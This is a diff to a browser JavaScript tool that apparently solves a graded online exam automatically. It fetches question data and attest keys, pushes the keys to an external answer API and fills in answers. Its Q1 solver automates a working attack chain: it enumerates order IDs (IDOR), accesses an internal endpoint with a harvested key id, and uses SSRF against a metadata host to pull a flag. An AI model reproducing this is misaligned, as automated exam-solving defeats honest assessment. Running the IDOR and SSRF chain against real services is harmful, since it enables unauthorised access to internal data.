@@ -114,9 +114,15 @@
     log("Pre-fetching exam data...");
 
     const fetches = [
-      // attest_key (same for Q6/Q7/Q8)
+      // Per-service attest keys (each Q6/Q7/Q8 has its OWN key!)
       fetchJSON(`/questionData?${qs}&questionId=q-durable-resume-server`).then(d => {
-        if (d.attest_key) _cache.attest_key = d.attest_key;
+        if (d.attest_key) _cache.attest_key_q6 = d.attest_key;
+      }).catch(() => {}),
+      fetchJSON(`/questionData?${qs}&questionId=q-merkle-vault-server`).then(d => {
+        if (d.attest_key) _cache.attest_key_q7 = d.attest_key;
+      }).catch(() => {}),
+      fetchJSON(`/questionData?${qs}&questionId=q-codebreaker-server`).then(d => {
+        if (d.attest_key) _cache.attest_key_q8 = d.attest_key;
       }).catch(() => {}),
       // Q10 characters
       fetchJSON(`/questionData?${qs}&questionId=q-tiniest-brain-server`).then(d => {
@@ -134,26 +140,28 @@
 
     await Promise.allSettled(fetches);
 
-    // Also try scraping attest_key from page <code> elements
-    if (!_cache.attest_key) {
-      for (const el of $$("code.border.rounded")) {
-        const txt = el.textContent.trim();
-        if (txt && txt.length >= 16 && !txt.includes(" ") && !txt.startsWith("(")) {
-          _cache.attest_key = txt; break;
-        }
-      }
-    }
-
     // Try to pick up AI Pipe token if the exam page already cached it
     if (globalThis.aiPipeToken) _cache.aiPipeToken = globalThis.aiPipeToken;
 
     const found = [];
-    if (_cache.attest_key) found.push(`attest_key=${_cache.attest_key.substring(0, 8)}...`);
+    const keyCount = [_cache.attest_key_q6, _cache.attest_key_q7, _cache.attest_key_q8].filter(Boolean).length;
+    if (keyCount) found.push(`${keyCount} attest keys`);
     if (_cache.q10?.characters) found.push(`Q10 chars=${_cache.q10.characters}`);
     if (_cache.q4?.data) found.push("Q4 brief");
     if (_cache.q5?.settings) found.push(`Q5 settings(${_cache.q5.settings.length})`);
     if (_cache.aiPipeToken) found.push("AI Pipe token");
     log(`Pre-fetched: ${found.length ? found.join(", ") : "none (try opening questions first)"}`, found.length ? "success" : "warn");
+  }
+
+  // ─── Deep object search helper ───
+  function deepFind(obj, key) {
+    if (!obj || typeof obj !== "object") return undefined;
+    if (key in obj) return obj[key];
+    for (const v of Object.values(obj)) {
+      const found = deepFind(v, key);
+      if (found !== undefined) return found;
+    }
+    return undefined;
   }
 
   // ─── Q1: Burn Notice — IDOR → access control → SSRF chain ───
@@ -163,9 +171,13 @@
 
     // Step 1: Start engagement
     let data = await fetchJSON(`/burn/?${qs}`);
-    let session = data.session;
-    const briefRef = data.authorized_vendor_ref || data.brief?.authorized_vendor_ref;
-    if (!briefRef) throw new Error("Q1: No authorized_vendor_ref in brief");
+    log(`Q1: Response keys: ${Object.keys(data).join(", ")}`);
+    let session = deepFind(data, "session");
+    const briefRef = deepFind(data, "authorized_vendor_ref");
+    if (!briefRef) {
+      log(`Q1: Full response: ${JSON.stringify(data).substring(0, 500)}`, "warn");
+      throw new Error("Q1: No authorized_vendor_ref found anywhere in brief response");
+    }
     log(`Q1: authorized_vendor_ref=${briefRef}`);
 
     // Step 2: IDOR — scan orders to find admin with matching vendor_ref
@@ -173,10 +185,12 @@
     for (let id = 1; id <= 30; id++) {
       try {
         const order = await fetchJSON(`/burn/orders?id=${id}&session=${encodeURIComponent(session)}&${qs}`, {}, 0);
-        session = order.session || session;
-        const staff = order.staff || order.service_accounts || [];
-        for (const acct of (Array.isArray(staff) ? staff : [staff])) {
-          if (acct.vendor_ref === briefRef) {
+        session = deepFind(order, "session") || session;
+        // Find staff/service_accounts anywhere in the response
+        const staff = deepFind(order, "staff") || deepFind(order, "service_accounts") || [];
+        const staffArr = Array.isArray(staff) ? staff : [staff];
+        for (const acct of staffArr) {
+          if (acct && acct.vendor_ref === briefRef) {
             adminOrderId = id;
             serviceKid = acct.kid;
             log(`Q1: Found admin order=${id}, kid=${serviceKid}`, "success");
@@ -190,16 +204,19 @@
 
     // Step 3: Access internal service with kid
     const internal = await fetchJSON(`/burn/internal?kid=${encodeURIComponent(serviceKid)}&session=${encodeURIComponent(session)}&${qs}`);
-    session = internal.session || session;
-    const metadataHost = internal.metadata_host || internal.runbook?.metadata_host;
+    session = deepFind(internal, "session") || session;
+    const metadataHost = deepFind(internal, "metadata_host");
     if (!metadataHost) throw new Error("Q1: No metadata_host from internal endpoint");
     log(`Q1: metadata_host=${metadataHost}`);
 
     // Step 4: SSRF — fetch flag from metadata
     const metaUrl = `http://${metadataHost}/flag`;
     const ssrf = await fetchJSON(`/burn/fetch?url=${encodeURIComponent(metaUrl)}&session=${encodeURIComponent(session)}&${qs}`);
-    const flag = ssrf.flag || ssrf.body?.flag || ssrf.data?.flag;
-    if (!flag) throw new Error("Q1: No flag from SSRF");
+    const flag = deepFind(ssrf, "flag");
+    if (!flag) {
+      log(`Q1: SSRF response: ${JSON.stringify(ssrf).substring(0, 300)}`, "warn");
+      throw new Error("Q1: No flag from SSRF");
+    }
     log(`Q1: flag=${flag}`, "success");
 
     return { admin_order_id: adminOrderId, service_kid: serviceKid, metadata_host: metadataHost, flag };
@@ -210,8 +227,14 @@
     log("Q2: Fetching emails...");
     const qs = `email=${encodeURIComponent(user.email)}&quizSign=${encodeURIComponent(user.quizSign)}`;
     const data = await fetchJSON(`/phish/?${qs}`);
-    const emails = data.emails || data.messages || [];
-    if (!emails.length) throw new Error("Q2: No emails returned");
+    log(`Q2: Response keys: ${Object.keys(data).join(", ")}`);
+    // Try multiple field names for the email list
+    const emails = data.emails || data.messages || data.inbox || data.items ||
+      (Array.isArray(data) ? data : []);
+    if (!emails.length) {
+      log(`Q2: Full response: ${JSON.stringify(data).substring(0, 500)}`, "warn");
+      throw new Error("Q2: No emails found in response");
+    }
     log(`Q2: Got ${emails.length} emails`);
 
     const results = {};
@@ -250,14 +273,22 @@
   }
 
   // ─── Q3: Deep Research — walk memo chain ───
+  function extractHandle(val) {
+    if (!val) return "";
+    if (typeof val === "string") return val;
+    return val.handle || val.h || val.id || val.memo_id || JSON.stringify(val);
+  }
+
   async function solveQ3(user) {
     log("Q3: Starting research run...");
     const qs = `email=${encodeURIComponent(user.email)}&quizSign=${encodeURIComponent(user.quizSign)}`;
     const start = await fetchJSON(`/research/?${qs}`);
-    let cursor = start.cursor;
-    const entryHandle = start.entry || start.entry_memo;
-    const authRef = start.authorized_project_ref;
-    const budget = start.read_budget || 50;
+    log(`Q3: Response keys: ${Object.keys(start).join(", ")}`);
+    let cursor = deepFind(start, "cursor");
+    const entryRaw = start.entry || start.entry_memo || start.entry_handle;
+    const entryHandle = extractHandle(entryRaw);
+    const authRef = start.authorized_project_ref || deepFind(start, "authorized_project_ref");
+    const budget = start.read_budget || deepFind(start, "read_budget") || 50;
     log(`Q3: entry=${entryHandle}, authRef=${authRef}, budget=${budget}`);
 
     const chain = [];
@@ -281,7 +312,7 @@
 
       for (const rel of related) {
         if (reads >= budget - 1) break;
-        const h = rel.handle || rel;
+        const h = extractHandle(rel);
         try {
           const peek = await fetchJSON(`/research/doc?h=${encodeURIComponent(h)}&cursor=${encodeURIComponent(cursor)}&${qs}`, {}, 0);
           cursor = peek.cursor || cursor;
@@ -420,49 +451,55 @@
     return answer;
   }
 
-  // ─── Q6/Q7/Q8: Auto-configure service URLs with attest key ───
+  // ─── Q6/Q7/Q8: Auto-configure service URLs with per-service attest keys ───
   async function setupServices(user) {
-    // Use pre-fetched attest_key
-    let attestKey = _cache.attest_key || "";
+    const qs = `email=${encodeURIComponent(user.email)}&quizSign=${encodeURIComponent(user.quizSign)}`;
+    const qidMap = {
+      q6: "q-durable-resume-server",
+      q7: "q-merkle-vault-server",
+      q8: "q-codebreaker-server",
+    };
 
-    // Try fetching if not cached
-    if (!attestKey) {
-      const qs = `email=${encodeURIComponent(user.email)}&quizSign=${encodeURIComponent(user.quizSign)}`;
-      for (const qid of ["q-durable-resume-server", "q-merkle-vault-server", "q-codebreaker-server"]) {
+    // Fetch any missing keys
+    for (const [svc, examId] of Object.entries(qidMap)) {
+      if (!_cache[`attest_key_${svc}`]) {
         try {
-          const d = await fetchJSON(`/questionData?${qs}&questionId=${qid}`, {}, 0);
-          if (d.attest_key) { attestKey = d.attest_key; _cache.attest_key = attestKey; break; }
+          const d = await fetchJSON(`/questionData?${qs}&questionId=${examId}`, {}, 0);
+          if (d.attest_key) _cache[`attest_key_${svc}`] = d.attest_key;
         } catch {}
       }
     }
 
-    // Try scraping from page
-    if (!attestKey) {
-      for (const el of $$("code.border.rounded")) {
-        const txt = el.textContent.trim();
-        if (txt && txt.length >= 16 && !txt.includes(" ") && !txt.startsWith("(")) {
-          attestKey = txt; break;
-        }
+    const configPayload = {};
+    let keyCount = 0;
+    for (const svc of ["q6", "q7", "q8"]) {
+      const k = _cache[`attest_key_${svc}`];
+      if (k) {
+        configPayload[`attest_key_${svc}`] = k;
+        keyCount++;
+        log(`${svc.toUpperCase()} attest key: ${k.substring(0, 8)}...`, "success");
+      } else {
+        log(`${svc.toUpperCase()} attest key: NOT FOUND`, "warn");
       }
     }
 
-    if (!attestKey) attestKey = prompt("Could not auto-detect attest_key. Paste it:");
-    if (!attestKey) { log("No attest key — skipping Q6/Q7/Q8", "warn"); return; }
+    if (keyCount === 0) {
+      const fallback = prompt("No attest keys found. Paste a shared key (or cancel):");
+      if (!fallback) { log("No keys — skipping Q6/Q7/Q8", "warn"); return; }
+      configPayload.attest_key = fallback;
+    }
 
-    log(`Attest key: ${attestKey.substring(0, 8)}...`, "success");
-
-    // Push to API
-    log("Setting attest key on API...");
+    // Push all keys to API in one call
+    log("Setting attest keys on API...");
     await fetchJSON(`${API_BASE}/${encodeURIComponent(user.email)}/config`, {
       method: "POST",
       headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({ attest_key: attestKey }),
+      body: JSON.stringify(configPayload),
     });
-    log("Attest key saved on API", "success");
+    log(`${keyCount} attest key(s) saved on API`, "success");
 
     const base = API_BASE;
     const email = encodeURIComponent(user.email);
-
     setAnswer("q-durable-resume-server", `${base}/${email}/svc/q6`);
     setAnswer("q-merkle-vault-server", `${base}/${email}/svc/q7`);
     setAnswer("q-codebreaker-server", `${base}/${email}/svc/q8`);
@@ -648,7 +685,8 @@
   const statusEl = document.getElementById("ga8-status");
   if (statusEl) {
     const parts = [`User: ${user.email}`];
-    if (_cache.attest_key) parts.push(`Attest key: ${_cache.attest_key.substring(0, 8)}...`);
+    const keys = ["q6", "q7", "q8"].filter(s => _cache[`attest_key_${s}`]);
+    if (keys.length) parts.push(`Keys: ${keys.join(",")}`);
     if (_cache.q10?.characters) parts.push(`Q10: ${_cache.q10.characters}`);
     statusEl.textContent = parts.join(" | ");
   }
